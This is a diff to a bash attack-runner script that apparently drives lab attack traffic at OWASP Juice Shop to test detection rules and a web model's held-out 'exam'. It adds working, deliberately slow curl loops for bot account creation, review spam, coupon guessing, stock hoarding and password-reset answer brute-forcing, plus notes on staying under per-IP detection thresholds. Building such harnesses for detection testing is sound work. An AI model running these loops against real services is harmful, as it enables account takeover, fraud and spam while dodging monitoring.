@@ -1,5 +1,5 @@
 #!/usr/bin/env bash
-# attack-runner.sh — Trigger named attack scenarios against Juice Shop via nginx.
+# attack-runner.sh — Trigger named attack scenarios against Juice Shop, through the gateway.
 #
 # Usage:
 #   attack-runner <scenario> [options]
@@ -24,9 +24,17 @@
 #   evasion_account_enum      — Email enumeration on non-login endpoints (no rule covers this)
 #   evasion_full              — Run all evasion scenarios in sequence
 #
+# Abuse scenarios (from OWASP's list of automated threats; no rule covers them). They were written after the web
+# model was finished, for its exam (ml/web/train.py), so nobody could have the model in mind for them:
+#   abuse_fake_accounts       — One bot opens account after account (OAT-019)
+#   abuse_review_spam         — The same advert as a review under many products (OAT-017)
+#   abuse_coupon_guess        — Trying discount codes on a basket (OAT-002)
+#   abuse_basket_hoard        — Putting the whole stock in baskets so nobody can buy it (OAT-021)
+#   abuse_reset_guess         — Guessing the security answer that resets someone's password (OAT-007)
+#
 set -euo pipefail
 
-TARGET="${TARGET:-http://nginx}"
+TARGET="${TARGET:-http://gateway}"
 USERS="/wordlists/users.txt"
 PASSWORDS="/wordlists/passwords.txt"
 PATHS="/wordlists/paths.txt"
@@ -221,7 +229,7 @@ scenario_evasion_distributed_cred() {
     # Sigma rule `brute_force`: event_type=login, status=failure, timeframe=60, count=5 (per IP)
     # Evasion: many different source IPs each send only 1-2 attempts. No single IP hits the threshold.
     # In Docker, all requests from this container come from one IP. We simulate distribution
-    # by using X-Forwarded-For (nginx logs $remote_addr, so this doesn't truly change the IP
+    # by using X-Forwarded-For (the gateway logs $remote_addr, so this doesn't truly change the IP
     # in the log — but in a real scenario with multiple attacker containers at different IPs
     # this is what happens). Here we simply throttle to 1 attempt every 15s from THIS container,
     # targeting the SAME username. The per-IP count stays ≤4/60s. The signal is: many failures
@@ -534,6 +542,77 @@ scenario_evasion_full() {
     green "[+] All evasion scenarios complete."
 }
 
+# ── Abuse: slow, one address, and mostly requests an ordinary visitor could make once ──
+
+BROWSER="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/141.0.0.0 Safari/537.36"
+pause() { sleep "$((RANDOM % ($2 - $1 + 1) + $1))"; }
+# send METHOD PATH JSON [TOKEN]: prints the answer's body, then its status on a line of its own
+send() {
+    curl -s -A "$BROWSER" -X "$1" -H "Content-Type: application/json" ${4:+-H "Authorization: Bearer $4"} \
+        -d "$3" -w '\n%{http_code}\n' "${TARGET}$2" || printf '\n000\n'
+}
+new_account() {
+    EMAIL="mail$RANDOM$RANDOM@post.test"
+    send POST /api/Users/ "{\"email\":\"$EMAIL\",\"password\":\"Lab-abuse-1\",\"passwordRepeat\":\"Lab-abuse-1\",\"securityQuestion\":{\"id\":2},\"securityAnswer\":\"x\"}"
+}
+# Sign in with an account of its own: sets TOKEN and BASKET
+own_session() {
+    new_account > /dev/null
+    local answer
+    answer=$(send POST /rest/user/login "{\"email\":\"$EMAIL\",\"password\":\"Lab-abuse-1\"}" | head -1)
+    TOKEN=$(jq -r '.authentication.token' <<< "$answer")
+    BASKET=$(jq -r '.authentication.bid' <<< "$answer")
+}
+
+scenario_abuse_fake_accounts() {
+    blue "[*] Abuse: fake accounts"
+    for i in $(seq 1 30); do
+        echo "  account $i -> $(new_account | tail -1)"
+        pause 3 8
+    done
+}
+
+scenario_abuse_review_spam() {
+    blue "[*] Abuse: review spam"
+    for i in $(seq 1 35); do
+        PRODUCT=$((RANDOM % 35 + 1))
+        echo "  review of product $PRODUCT -> $(send PUT "/rest/products/$PRODUCT/reviews" '{"message":"Best prices at cheap-juice.test, order today!","author":"Anonymous"}' | tail -1)"
+        pause 2 6
+    done
+}
+
+scenario_abuse_coupon_guess() {
+    blue "[*] Abuse: guessing discount codes"
+    own_session
+    for i in $(seq 1 35); do
+        CODE=$(tr -dc 'A-Za-z0-9' < /dev/urandom | head -c 10 || true)
+        echo "  code $i -> $(send PUT "/rest/basket/$BASKET/coupon/$CODE" '{}' "$TOKEN" | tail -1)"
+        pause 2 6
+    done
+}
+
+scenario_abuse_basket_hoard() {
+    blue "[*] Abuse: hoarding the stock"
+    own_session
+    for PRODUCT in $(seq 1 35); do
+        ANSWER=$(send POST /api/BasketItems/ "{\"ProductId\":$PRODUCT,\"BasketId\":\"$BASKET\",\"quantity\":1}" "$TOKEN")
+        ITEM=$(head -1 <<< "$ANSWER" | jq -r '.data.id // empty' 2>/dev/null || true)
+        echo "  product $PRODUCT -> $(tail -1 <<< "$ANSWER")"
+        if [ -n "$ITEM" ]; then echo "  all of it -> $(send PUT "/api/BasketItems/$ITEM" '{"quantity":5}' "$TOKEN" | tail -1)"; fi
+        pause 2 5
+    done
+}
+
+scenario_abuse_reset_guess() {
+    blue "[*] Abuse: guessing a security answer"
+    curl -s -A "$BROWSER" -o /dev/null "${TARGET}/rest/user/security-question?email=bender@juice-sh.op" || true
+    for ANSWER in Rex Max Bella Luna Fry Leela Zoidberg Planet Express Rosie Buddy Rocky Coco Lucky Shadow Ginger Oscar Milo \
+                  Molly Daisy Jack Toby Sam Lola Sadie Ruby Duke Zeus Bear Tucker Oliver Leo Charlie Cooper Riley; do
+        echo "  $ANSWER -> $(send POST /rest/user/reset-password "{\"email\":\"bender@juice-sh.op\",\"answer\":\"$ANSWER\",\"new\":\"Lab-abuse-1\",\"repeat\":\"Lab-abuse-1\"}" | tail -1)"
+        pause 2 6
+    done
+}
+
 usage() {
     echo "Usage: attack-runner <scenario>"
     echo ""
@@ -558,6 +637,13 @@ usage() {
     echo "  evasion_slow_exfil       Chunked small downloads over time"
     echo "  evasion_account_enum     Email enumeration on non-login endpoints"
     echo "  evasion_full             Run all evasion scenarios in sequence"
+    echo ""
+    echo "Abuse scenarios (no rule covers them; the web model's exam):"
+    echo "  abuse_fake_accounts      One bot opens account after account"
+    echo "  abuse_review_spam        The same advert as a review under many products"
+    echo "  abuse_coupon_guess       Trying discount codes"
+    echo "  abuse_basket_hoard       Putting the whole stock in a basket"
+    echo "  abuse_reset_guess        Guessing the security answer that resets a password"
     exit 1
 }
 
@@ -584,5 +670,10 @@ case "$1" in
     evasion_slow_exfil)       scenario_evasion_slow_exfil ;;
     evasion_account_enum)     scenario_evasion_account_enum ;;
     evasion_full)             scenario_evasion_full ;;
+    abuse_fake_accounts)      scenario_abuse_fake_accounts ;;
+    abuse_review_spam)        scenario_abuse_review_spam ;;
+    abuse_coupon_guess)       scenario_abuse_coupon_guess ;;
+    abuse_basket_hoard)       scenario_abuse_basket_hoard ;;
+    abuse_reset_guess)        scenario_abuse_reset_guess ;;
     *)                        red "Unknown scenario: $1"; usage ;;
 esac
